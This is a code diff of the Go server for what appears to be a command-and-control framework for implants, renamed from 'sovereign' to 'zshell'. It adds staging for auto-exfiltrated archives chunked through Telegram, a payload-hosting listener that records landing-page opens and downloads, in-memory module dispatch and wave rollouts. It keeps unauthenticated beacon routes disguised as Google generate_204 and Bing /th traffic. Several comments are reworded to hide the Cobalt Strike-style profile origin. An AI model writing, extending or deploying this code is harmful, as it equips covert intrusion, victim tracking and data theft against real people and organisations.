@@ -20,12 +20,12 @@ import (
 	"github.com/gin-gonic/gin"
 	"github.com/gorilla/websocket"
 	"github.com/prometheus/client_golang/prometheus"
-	"github.com/r0si/sovereign/internal/config"
-	"github.com/r0si/sovereign/internal/crypto"
-	"github.com/r0si/sovereign/internal/db"
-	"github.com/r0si/sovereign/internal/payload"
-	"github.com/r0si/sovereign/internal/server/middleware"
-	"github.com/r0si/sovereign/internal/server/opsec"
+	"github.com/r0si/zshell/internal/config"
+	"github.com/r0si/zshell/internal/crypto"
+	"github.com/r0si/zshell/internal/db"
+	"github.com/r0si/zshell/internal/payload"
+	"github.com/r0si/zshell/internal/server/middleware"
+	"github.com/r0si/zshell/internal/server/opsec"
 	"golang.org/x/sync/singleflight"
 	"gorm.io/gorm"
 )
@@ -101,6 +101,11 @@ type Server struct {
 	// allowed to complete the task. A bare test server lazily creates the map.
 	screenshotChunks  map[uint]*screenshotChunkBuffer
 	screenshotChunkMu sync.Mutex
+	// Auto-exfil staged archives (telegram_pack upload chunks chained by MAC).
+	// Lazily created; see stagedArchive in screenshot_chunks.go. Guarded by its
+	// own mutex so screenshot staging and archive assembly never share a lock.
+	stagedArchives  map[uint]*stagedArchive
+	stagedArchiveMu sync.Mutex
 	// remoteInputLimiter throttles remote desktop input events per
 	// (operator, agent). Value type: zero value works on bare test servers.
 	remoteInputLimiter fixedWindowLimiter
@@ -222,6 +227,28 @@ type Server struct {
 	extraListeners   map[string]io.Closer
 	extraListenersMu sync.Mutex
 
+	// Dedicated read-only payload hosting listener (config payload_host.*).
+	// Kept outside extraListeners: it is not a C2 transport and the
+	// operator-plane listener-health view must not list it as one.
+	payloadHostSrv *payloadHost
+	payloadHostMu  sync.Mutex
+	// Delivery instrumentation (landing-page opens + payload downloads),
+	// recorded by the payload host and the panel download route and read
+	// through GET /api/payloads/events. In-memory, bounded, lazily evicted.
+	payloadEvents payloadEventLog
+
+	// External MCP server listener (config mcp.*), nil when disabled.
+	mcpSrv *mcpServer
+	mcpMu  sync.Mutex
+
+	// Runtime memory-module registry + single-use dispatch tokens.
+	runtimeModules   *runtimeModuleStore
+	runtimeModulesMu sync.Mutex
+
+	// Serializes rollout scheduler advances and operator rollout actions, so a
+	// wave is never evaluated and dispatched twice at the same time.
+	rolloutMu sync.Mutex
+
 	// Opt-in profiling listener (config server.pprof_addr). Kept out of
 	// extraListeners on purpose: those entries are operator listeners and the
 	// listener-health endpoint walks them, while this one only ever serves
@@ -281,10 +308,9 @@ type Server struct {
 
 	// Bulk operation history ring buffer. bulkHistorySeq feeds the row ids, which
 	// must stay unique after the ring wraps (the console keys its list by them).
-	placementsCache placementsCache
-	bulkHistory     []BulkResult
-	bulkHistorySeq  uint64
-	bulkHistoryMu   sync.Mutex
+	bulkHistory    []BulkResult
+	bulkHistorySeq uint64
+	bulkHistoryMu  sync.Mutex
 
 	// Per-agent task queue depth tracking (agentID → pending task count)
 	agentPendingTasks   map[string]int
@@ -1033,9 +1059,8 @@ func (s *Server) registerOperatorPlane(engine *gin.Engine) {
 }
 
 // registerBeaconPlane registers the unauthenticated implant surface on one engine:
-// the beacon endpoints (including the malleable aliases), the root-level beacon URIs a
-// profile can bake in, the catch-all that turns unknown non-JSON paths into beacon
-// decodes, and external C2. None of it requires a session, and none of it changes when
+// the beacon endpoints, the root-level beacon URIs, the catch-all that turns unknown
+// non-JSON paths into beacon decodes, and external C2. None of it requires a session, and none of it changes when
 // the operator plane moves to its own port.
 func (s *Server) registerBeaconPlane(engine *gin.Engine) {
 	// Agent Beacon API (no auth — agents check in unauthenticated)
@@ -1050,7 +1075,7 @@ func (s *Server) registerBeaconPlane(engine *gin.Engine) {
 		beaconAPI.POST("/beacon", s.handleBeacon)
 		beaconAPI.POST("/screen_frame", s.handleScreenFrame)
 
-		// Malleable profile support (similar to Cobalt Strike)
+		// Legacy beacon aliases kept for already-deployed implants.
 		beaconAPI.POST("/generate_204", s.handleBeacon)
 		beaconAPI.POST("/th", s.handleBeacon)
 		beaconAPI.GET("/generate_204", s.handleBeacon)
@@ -1060,7 +1085,7 @@ func (s *Server) registerBeaconPlane(engine *gin.Engine) {
 		beaconAPI.GET("/collect", s.handleBeacon)
 	}
 
-	// Root-level malleable profile routes (agent beacon_uri does NOT include /api/v1/ prefix).
+	// Root-level beacon routes (the default beacon_uri does not include the /api/v1/ prefix).
 	// These sit outside the beaconAPI group, so apply the same rate limit and
 	// traffic capture explicitly. Without the limiter, these endpoints were an
 	// unbounded path into the decrypt hot path.
@@ -1072,12 +1097,10 @@ func (s *Server) registerBeaconPlane(engine *gin.Engine) {
 	engine.POST("/collect", middleware.RequestBodyLimit(BeaconMaxBodySize), s.rateLimiter.Limit(), s.beaconAdmission(), s.trafficMiddleware(), s.handleBeacon)
 	engine.GET("/collect", middleware.RequestBodyLimit(BeaconMaxBodySize), s.rateLimiter.Limit(), s.beaconAdmission(), s.trafficMiddleware(), s.handleBeacon)
 
-	// Catch-all for profile-defined beacon URIs (e.g. bing /th?id=...)
+	// Catch-all for beacon URIs that predate the default /collect endpoint.
 	engine.GET("/th", middleware.RequestBodyLimit(BeaconMaxBodySize), s.rateLimiter.Limit(), s.beaconAdmission(), s.trafficMiddleware(), s.handleBeacon)
 	engine.POST("/th", middleware.RequestBodyLimit(BeaconMaxBodySize), s.rateLimiter.Limit(), s.beaconAdmission(), s.trafficMiddleware(), s.handleBeacon)
-	// Custom profile URIs must beacon even when no global malleable preset is
-	// enabled: per-implant profiles bake arbitrary URIs at build time. Gate on
-	// the Accept header (not the malleable flag) so JSON operator requests on
+	// Gate on the Accept header so JSON operator requests on
 	// unmatched paths still answer 404 while any non-JSON client falls through
 	// to beacon decoding, which rejects non-beacon bodies with 400. Rate limit + body limit apply
 	// before the decrypt hot path in all cases.
